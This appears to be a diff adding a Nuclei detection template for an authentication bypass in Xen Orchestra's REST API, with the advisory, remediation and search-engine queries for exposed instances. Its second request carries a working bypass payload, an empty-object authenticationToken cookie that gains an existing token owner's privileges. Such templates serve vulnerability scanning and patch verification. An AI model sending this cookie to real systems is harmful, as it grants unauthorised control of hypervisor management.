@@ -1,0 +1,52 @@
+id: vates-sa-2026-062
+
+info:
+  name: Xen Orchestra - Empty-Object Authentication Token Bypass
+  author: alex700
+  severity: critical
+  description: |
+    Xen Orchestra contains an authentication bypass vulnerability. The REST API authenticates an empty-object authentication token cookie as the owner of an existing unexpired token, allowing an unauthenticated attacker to gain the privileges of that token owner, potentially leading to full Xen Orchestra compromise.
+  impact: |
+    An unauthenticated attacker may gain the privileges of an existing token owner and compromise the Xen Orchestra instance and managed hypervisors.
+  remediation: |
+    Upgrade Xen Orchestra to 6.9.2 or later on the stable channel, or 6.10.1 or later on the latest channel.
+  reference:
+    - https://docs.vates.tech/security-advisories/advisories/2026/vates-sa-2026-062/
+    - https://github.com/vatesfr/xen-orchestra/pull/10748
+  metadata:
+    verified: true
+    max-request: 2
+    vendor: vates
+    product: xen_orchestra
+    shodan-query: http.title:"Xen Orchestra"
+    fofa-query: title="Xen Orchestra"
+  tags: vates,xen-orchestra,auth-bypass,vsa2026
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        GET /rest/v0/users/me HTTP/1.1
+        Host: {{Hostname}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 401'
+        condition: and
+        internal: true
+
+  - raw:
+      - |
+        GET /rest/v0/users/me HTTP/1.1
+        Host: {{Hostname}}
+        Cookie: authenticationToken=j:%7B%7D
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 307'
+          - 'regex("^/rest/v0/users/[0-9a-f]{8}(-[0-9a-f]{4}){3}-[0-9a-f]{12}$", location)'
+        condition: and
+# digest: 490a0046304402201d655833880a9894fb4eba6ea15358aa12e29fb48b7fe10672aeecc2f84e81d90220523fa34f3af63f2b1ebdc05aacec6045bc36b81f299a79ee1bf4ebc119326b27:922c64590222798bb761d5b6d8e72950
